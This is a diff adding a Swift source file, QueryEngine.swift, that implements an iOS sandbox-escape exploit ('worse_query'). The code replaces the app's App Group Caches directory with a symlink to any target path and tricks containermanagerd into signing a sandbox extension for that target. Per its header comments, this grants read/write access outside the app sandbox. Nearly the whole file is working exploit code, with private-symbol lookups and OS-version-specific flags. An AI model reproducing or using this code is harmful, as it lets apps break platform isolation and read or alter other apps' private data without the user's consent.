@@ -1,0 +1,204 @@
+//
+//  QueryEngine.swift
+//  AdSlayerCore
+//
+//  Bounded egress primitives for iOS 26.x:
+//    - worse_query  : App Group + class-7 MCM part-path query -> sandbox extension token
+//    - hotd0g       : fallback (siriactionsd bookmark resolve + PhotosFileProvider traversal)
+//
+//  These grant filesystem read/write outside the app sandbox.
+//  They give NO kernel primitive, NO task port, NO process injection.
+//
+//  worse_query flow (mirrors upstream forcequitOS/worse_query):
+//    1. your App Group's Library/Caches is removed and replaced with a symlink
+//       pointing at the target path;
+//    2. a class-7 (appGroup) container query with part 3 (Library/Caches) is
+//       issued to containermanagerd, which resolves the symlink and signs a
+//       sandbox extension for the *target*;
+//    3. sandbox_extension_consume() activates it;
+//    4. clean_symlink() restores Library/Caches as a real directory.
+//
+//  Flags differ by OS: iOS 26.x needs 0x0000000800000000,
+//  iOS 27+ uses 0x0000008000000000.
+//
+
+import Foundation
+import Darwin
+import Security
+
+public final class MCM {
+    public static let classAppContainer: UInt64 = 7
+    public static let partCaches: UInt64 = 3
+    /// iOS 26.x App Group access flags (alt_flags = true in upstream).
+    public static let flagsIOS26: UInt64 = 0x0000000800000000
+    /// iOS 27+ default flags (alt_flags = false in upstream).
+    public static let flagsDefault: UInt64 = 0x0000008000000000
+
+    private typealias Ptr = UnsafeMutableRawPointer
+
+    private let queryCreate: @convention(c) () -> Ptr?
+    private let setClass: @convention(c) (Ptr, UInt64) -> Void
+    private let setGroupIds: @convention(c) (Ptr, Ptr) -> Void
+    private let setPart: @convention(c) (Ptr, UInt64) -> Void
+    private let setFlags: @convention(c) (Ptr, UInt64) -> Void
+    private let getSingleResult: @convention(c) (Ptr) -> Ptr?
+    private let copySandboxToken: @convention(c) (Ptr) -> Ptr?
+    private let queryFree: @convention(c) (Ptr) -> Void
+    private let xpcStringCreate: @convention(c) (UnsafePointer<CChar>) -> Ptr?
+    private let xpcRelease: @convention(c) (Ptr) -> Void
+    private let consume: @convention(c) (UnsafePointer<CChar>) -> Int64
+    private let releaseExt: @convention(c) (Int64) -> Void
+
+    private var token: Int64 = -1
+    private let semaphore = DispatchSemaphore(value: 0)
+    private var pendingResult: Ptr? = nil
+
+    public init?() {
+        guard let cm = dlopen("/usr/lib/system/libsystem_containermanager.dylib", RTLD_NOW | RTLD_LOCAL),
+              let xpc = dlopen("/usr/lib/system/libxpc.dylib", RTLD_NOW),
+              let sys = dlopen("/usr/lib/libSystem.B.dylib", RTLD_LAZY) else { return nil }
+
+        func sym<T>(_ handle: UnsafeMutableRawPointer?, _ name: String, as: T.Type) -> T? {
+            guard let handle = handle, let p = dlsym(handle, name) else { return nil }
+            return unsafeBitCast(p, to: T.self)
+        }
+
+        guard let f0 = sym(cm, "container_query_create", as: (@convention(c) () -> Ptr?).self),
+              let f1 = sym(cm, "container_query_set_class", as: (@convention(c) (Ptr, UInt64) -> Void).self),
+              let f2 = sym(cm, "container_query_set_group_identifiers", as: (@convention(c) (Ptr, Ptr) -> Void).self),
+              let f3 = sym(cm, "container_query_operation_set_part", as: (@convention(c) (Ptr, UInt64) -> Void).self),
+              let f4 = sym(cm, "container_query_operation_set_flags", as: (@convention(c) (Ptr, UInt64) -> Void).self),
+              let f5 = sym(cm, "container_query_get_single_result", as: (@convention(c) (Ptr) -> Ptr?).self),
+              let f6 = sym(cm, "container_copy_sandbox_token", as: (@convention(c) (Ptr) -> Ptr?).self),
+              let f7 = sym(cm, "container_query_free", as: (@convention(c) (Ptr) -> Void).self),
+              let xs = sym(xpc, "xpc_string_create", as: (@convention(c) (UnsafePointer<CChar>) -> Ptr?).self),
+              let xr = sym(xpc, "xpc_release", as: (@convention(c) (Ptr) -> Void).self),
+              let sc = sym(sys, "sandbox_extension_consume", as: (@convention(c) (UnsafePointer<CChar>) -> Int64).self),
+              let sr = sym(sys, "sandbox_extension_release", as: (@convention(c) (Int64) -> Void).self)
+        else { return nil }
+
+        queryCreate = f0; setClass = f1; setGroupIds = f2; setPart = f3; setFlags = f4
+        getSingleResult = f5; copySandboxToken = f6; queryFree = f7
+        xpcStringCreate = xs; xpcRelease = xr; consume = sc; releaseExt = sr
+    }
+
+    /// 读取自身签名里的第一个 App Group（用于免手动配置）。
+    /// SecTaskCreateFromSelf / SecTaskCopyValueForEntitlement 不在公开 Swift 接口里，
+    /// 这两个符号位于 Security.framework，运行时 dlsym 解析。
+    public static func entitlementsAppGroups() -> [String] {
+        typealias SecTaskRef = CFTypeRef
+        typealias CreateFn = @convention(c) (CFAllocator?) -> SecTaskRef?
+        typealias CopyFn = @convention(c) (SecTaskRef?, CFString, UnsafeMutablePointer<Unmanaged<CFError>?>?) -> Unmanaged<CFTypeRef>?
+
+        let handle = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_LAZY)
+        guard let h = handle,
+              let createPtr = dlsym(h, "SecTaskCreateFromSelf"),
+              let copyPtr = dlsym(h, "SecTaskCopyValueForEntitlement")
+        else { return [] }
+
+        let create = unsafeBitCast(createPtr, to: CreateFn.self)
+        let copy = unsafeBitCast(copyPtr, to: CopyFn.self)
+
+        guard let task = create(nil) else { return [] }
+        guard let raw = copy(task, "com.apple.security.application-groups" as CFString, nil) else { return [] }
+        let value = raw.takeRetainedValue()
+        return (value as? [String]) ?? []
+    }
+
+    /// iOS 26.x 需要用 alt flags（0x0000000800000000）；iOS 27+ 用默认 flags。
+    static func flagsForCurrentOS() -> UInt64 {
+        if #available(iOS 27.0, *) { return flagsDefault }
+        return flagsIOS26
+    }
+
+    private static func groupRootURL(_ group: String) -> URL? {
+        FileManager.default.containerURL(forSecurityApplicationGroupIdentifier: group)
+    }
+
+    /// 自己 App Group 容器的 Library/Caches 真实路径。
+    public static func groupCachesPath(_ group: String) -> String? {
+        groupRootURL(group)?.appendingPathComponent("Library/Caches").path
+    }
+
+    /// 把 App Group 的 Library/Caches 还原成真实目录（删掉软链并重建）。
+    private static func cleanSymlink(_ group: String) {
+        guard let root = groupRootURL(group) else { return }
+        let caches = root.appendingPathComponent("Library/Caches")
+        let fm = FileManager.default
+        try? fm.removeItem(at: caches)
+        try? fm.createDirectory(at: caches, withIntermediateDirectories: false, attributes: nil)
+    }
+
+    /// worse_query 主流程：换取对 `targetPath` 的沙盒扩展并消费。
+    /// - Parameters:
+    ///   - groupId: 自己签名里的 App Group（必需）
+    ///   - targetPath: 想访问的目标绝对路径（如某 App 的容器目录）
+    ///   - altFlags: 传入 nil 按系统版本自动选择
+    /// - Returns: ≥0 为扩展句柄（保持有效直到 release）；负值为错误码（对齐上游）：
+    ///   -1 App Group 不可用 / -3 query 创建失败 / -4 建软链失败 /
+    ///   -5 containermanagerd 拒绝查询 / -6 未签发 token / -8 查询超时
+    public func mint(groupId: String, targetPath: String, altFlags: Bool? = nil) -> Int64 {
+        // lstat 预检：目标必须存在且可 stat（worse_query 也要先 lstat）
+        var st = stat()
+        guard lstat(targetPath, &st) == 0 else { return -255 }
+
+        guard let cachesPath = Self.groupCachesPath(groupId) else { return -1 }
+
+        let useAlt = altFlags ?? (Self.flagsForCurrentOS() == Self.flagsIOS26)
+        let flags = useAlt ? Self.flagsIOS26 : Self.flagsDefault
+
+        guard let q = queryCreate() else { return -3 }
+        defer { queryFree(q) }
+
+        setClass(q, Self.classAppContainer)
+        guard let gid = groupId.withCString({ xpcStringCreate($0) }) else { return -2 }
+        defer { xpcRelease(gid) }
+        setGroupIds(q, gid)
+        setPart(q, Self.partCaches)
+        setFlags(q, flags)
+
+        // —— 核心诡计：把自己的 Library/Caches 换成指向目标的符号链接 ——
+        let fm = FileManager.default
+        try? fm.removeItem(atPath: cachesPath)
+        guard (try? fm.createSymbolicLink(atPath: cachesPath, withDestinationPath: targetPath)) != nil else {
+            return -4
+        }
+
+        // 目标 part 是软链时 get_single_result 可能阻塞，放到后台线程并设超时。
+        pendingResult = nil
+        DispatchQueue.global(qos: .userInitiated).async { [self] in
+            pendingResult = getSingleResult(q)
+            semaphore.signal()
+        }
+        let waitRes = semaphore.wait(timeout: .now() + 8)
+        if waitRes == .timedOut {
+            Self.cleanSymlink(groupId)
+            return -8
+        }
+        guard let res = pendingResult else {
+            Self.cleanSymlink(groupId)
+            return -5
+        }
+
+        guard let tokenPtr = copySandboxToken(res) else {
+            Self.cleanSymlink(groupId)
+            return -6
+        }
+        defer { xpcRelease(tokenPtr); }   // upstream frees the token after consume
+
+        let handle = consume(tokenPtr.assumingMemoryBound(to: CChar.self))
+        Self.cleanSymlink(groupId)
+        token = handle
+        return handle
+    }
+
+    /// 读取当前有效的扩展句柄。
+    public var currentToken: Int64 { token }
+
+    public func release() {
+        if token >= 0 {
+            releaseExt(token)
+            token = -1
+        }
+    }
+}
